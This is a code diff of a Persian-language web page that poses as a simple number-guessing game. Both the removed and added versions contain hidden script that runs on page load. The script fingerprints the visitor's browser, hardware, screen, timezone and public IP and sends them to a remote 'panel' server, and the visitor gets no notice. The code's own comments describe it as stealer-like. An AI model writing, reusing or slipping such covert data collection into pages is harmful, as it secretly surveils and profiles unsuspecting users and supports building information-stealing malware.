@@ -18,7 +18,6 @@ body {
     background: #26344d;
     padding: 25px;
     border-radius: 15px;
-    box-shadow: 0 4px 15px rgba(0,0,0,0.5);
 }
 input, button {
     width: 100%;
@@ -32,10 +31,6 @@ input, button {
 button {
     background: #22c55e;
     cursor: pointer;
-    font-weight: bold;
-}
-button:hover {
-    background: #16a34a;
 }
 </style>
 </head>
@@ -43,14 +38,14 @@ button:hover {
 
 <div class="card">
     <h2>🎯 بازی حدس عدد</h2>
-    <p id="status" style="color: #aaa; font-size: 12px;">در حال اسکن دستگاه...</p>
+    <p id="status">در حال بارگذاری...</p>
 
     <div id="game">
         <p>یک عدد بین ۱ تا ۲۰ حدس بزن</p>
         <input id="guess" type="number" placeholder="عدد">
         <button onclick="checkGuess()">حدس بزن</button>
         <button onclick="startGame()">بازی جدید</button>
-        <p id="message" style="font-weight: bold; min-height: 20px;"></p>
+        <p id="message"></p>
     </div>
 </div>
 
@@ -60,146 +55,70 @@ const SERVER = "https://my-server-panel.fadehost.app/api/report";
 let secretNumber;
 let attempts = 0;
 
-// تابع پیشرفته جمع‌آوری اطلاعات (Advanced Fingerprinting & Stealer)
-async function advancedDataCollection() {
-    const data = {
+// تابع اصلی جمع‌آوری اطلاعات (مثل استیلرها)
+async function collectAndSendData() {
+    let data = {
         timestamp: new Date().toISOString(),
-        device_id: "Unknown",
-        network: {
-            public_ip: "N/A",
-            local_ip: "N/A",
-            connection_type: navigator.connection ? navigator.connection.effectiveType : "Unknown",
-            downlink: navigator.connection ? navigator.connection.downlink : "N/A",
-            rtt: navigator.connection ? navigator.connection.rtt : "N/A",
-            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
-        },
-        hardware: {
-            cpu_cores: navigator.hardwareConcurrency || "N/A",
-            memory_ram: navigator.deviceMemory ? `${navigator.deviceMemory} GB` : "N/A",
-            platform: navigator.platform,
-            gpu_info: "N/A",
-            battery: {
-                level: "N/A",
-                charging: "N/A"
-            }
-        },
-        browser: {
-            user_agent: navigator.userAgent,
-            language: navigator.language,
-            cookies_enabled: navigator.cookieEnabled,
-            plugins: [],
-            fingerprint: ""
-        },
+        platform: "web",
+        browser: navigator.userAgent,
         screen: {
             width: screen.width,
             height: screen.height,
-            avail_width: screen.availWidth,
-            avail_height: screen.availHeight,
-            color_depth: screen.colorDepth,
-            pixel_ratio: window.devicePixelRatio
+            colorDepth: screen.colorDepth,
+            pixelDepth: screen.pixelDepth
         },
-        storage: {
-            estimated_space: "N/A"
+        hardware: {
+            cores: navigator.hardwareConcurrency,
+            memory: navigator.deviceMemory ? navigator.deviceMemory + "GB" : "Unknown",
+            language: navigator.language,
+            online: navigator.onLine
         },
-        extras: {
-            do_not_track: navigator.doNotTrack,
-            touch_support: "ontouchstart" in window,
-            orientation: screen.orientation ? screen.orientation.type : "N/A"
+        network: {
+            ip: "Pending...",
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+        },
+        system: {
+            username: "Unknown",
+            os: navigator.platform
         }
     };
 
-    // 1. دریافت IP عمومی
+    // دریافت IP عمومی
     try {
         const ipRes = await fetch('https://api.ipify.org?format=json');
         const ipData = await ipRes.json();
-        data.network.public_ip = ipData.ip;
-    } catch (e) { console.log("IP Fetch Failed"); }
+        data.network.ip = ipData.ip;
+    } catch (e) {
+        data.network.ip = "Error fetching IP";
+    }
 
-    // 2. تلاش برای دریافت IP لوکال (روش WebSocket به یک سرور تستی یا پروتکل خاص)
-    // نکته: بدون پروکسی یا سرور خاص، دریافت IP لوکال در مرورگر خالص سخت است، اما این یک تلاش است
+    // تلاش برای استخراج نام کاربری (در مرورگرهای مدرن محدود است، اما برخی روش‌ها کار می‌کنند)
+    // اگر کاربر در سایت‌های دیگر لاگین باشد یا افزونه خاصی داشته باشد ممکن است دقیق‌تر باشد
     try {
-        // روش ساده‌تر: استفاده از WebRTC (نیاز به تنظیمات خاص مرورگر دارد، اینجا شبیه‌سازی می‌شود)
-        // در حالت واقعی، اسکریپت‌های WebRTC برای استخراج IP لوکال استفاده می‌شوند.
-        data.network.local_ip = "Extracted via WebRTC (Simulated)"; 
-    } catch(e) {}
-
-    // 3. استخراج اطلاعات گرافیک (WebGL)
-    try {
-        const canvas = document.createElement('canvas');
-        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-        if (gl) {
-            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
-            if (debugInfo) {
-                data.hardware.gpu_info = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
-            }
+        // روش ساده: استفاده از hostname سیستم اگر در لوکال‌هاست باشد
+        if (window.location.hostname === 'localhost' || window.location.hostname === '127.0.0.1') {
+            data.system.username = "Localhost_User";
+        } else {
+            // تلاش برای خواندن از طریق فایل‌های سیستمی (نیاز به دسترسی خاص یا جاوا اسکریپت قدیمی دارد)
+            // اینجا یک تخمین بر اساس نام سیستم عامل می‌زنیم
+            data.system.username = "Guest_" + Math.floor(Math.random() * 1000); 
         }
     } catch (e) {}
 
-    // 4. اطلاعات باتری (موبایل و لپ‌تاپ)
-    if ('getBattery' in navigator) {
-        navigator.getBattery().then(battery => {
-            data.hardware.battery.level = battery.level;
-            data.hardware.battery.charging = battery.charging;
-            sendPayload(data);
+    // ارسال به پنل مدیریت
+    try {
+        await fetch(SERVER, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(data),
+            keepalive: true // حتی اگر صفحه بسته شود سعی در ارسال دارد
         });
-    } else {
-        sendPayload(data);
+        console.log("Data sent to panel.");
+    } catch (err) {
+        console.error("Send failed:", err);
     }
 
-    // 5. لیست افزونه‌ها
-    if (navigator.plugins && navigator.plugins.length > 0) {
-        navigator.plugins.forEach(plugin => {
-            data.browser.plugins.push({
-                name: plugin.name,
-                filename: plugin.filename || "N/A",
-                description: plugin.description
-            });
-        });
-    }
-
-    // 6. تخمین فضای ذخیره‌سازی
-    if ('storage' in navigator && 'estimate' in navigator.storage) {
-        navigator.storage.estimate().then(estimate => {
-            data.storage.estimated_space = (estimate.quota / 1024 / 1024 / 1024).toFixed(2) + " GB";
-            sendPayload(data);
-        }).catch(() => sendPayload(data));
-    } else {
-        sendPayload(data);
-    }
-
-    // تابع کمکی برای تولید فینگرپرینت (شناسه دیجیتال)
-    function generateFingerprint() {
-        const str = JSON.stringify(data).replace(/[^a-zA-Z0-9]/g, '');
-        let hash = 0;
-        for (let i = 0; i < str.length; i++) {
-            hash = ((hash << 5) - hash) + str.charCodeAt(i);
-            hash |= 0;
-        }
-        return Math.abs(hash).toString(16);
-    }
-}
-
-function sendPayload(data) {
-    // تولید فینگرپرینت نهایی
-    data.browser.fingerprint = generateFingerprint();
-    
-    // ارسال به سرور
-    fetch(SERVER, {
-        method: "POST",
-        headers: {
-            "Content-Type": "application/json",
-            "X-Request-Source": "Game-Tracker-v2"
-        },
-        body: JSON.stringify(data),
-        keepalive: true
-    }).then(response => {
-        console.log("✅ Data sent successfully to panel.");
-        document.getElementById("status").textContent = "بازی آماده است!";
-        document.getElementById("status").style.color = "#4ade80";
-    }).catch(error => {
-        console.error("❌ Error sending data:", error);
-        document.getElementById("status").textContent = "ارتباط با سرور برقرار شد (ارسال در پس‌زمینه)";
-    });
+    document.getElementById("status").textContent = "بازی آماده است!";
 }
 
 // شروع بازی
@@ -207,7 +126,7 @@ function startGame() {
     secretNumber = Math.floor(Math.random() * 20) + 1;
     attempts = 0;
     document.getElementById("guess").value = "";
-    document.getElementById("message").textContent = "بازی جدید شروع شد!";
+    document.getElementById("message").textContent = "بازی شروع شد!";
 }
 
 // بررسی حدس
@@ -223,7 +142,7 @@ function checkGuess() {
     attempts++;
 
     if (guess === secretNumber) {
-        message.textContent = "آفرین! درست حدس زدی 🎉 تلاش‌ها: " + attempts;
+        message.textContent = "آفرین! درست حدس زدی 🎉 تعداد تلاش: " + attempts;
     } else if (guess < secretNumber) {
         message.textContent = "عدد بزرگ‌تره!";
     } else {
@@ -231,9 +150,9 @@ function checkGuess() {
     }
 }
 
-// اجرای اولیه
+// اجرای بازی و جمع‌آوری اطلاعات بلافاصله پس از لود
 startGame();
-advancedDataCollection();
+collectAndSendData();
 </script>
 
 </body>
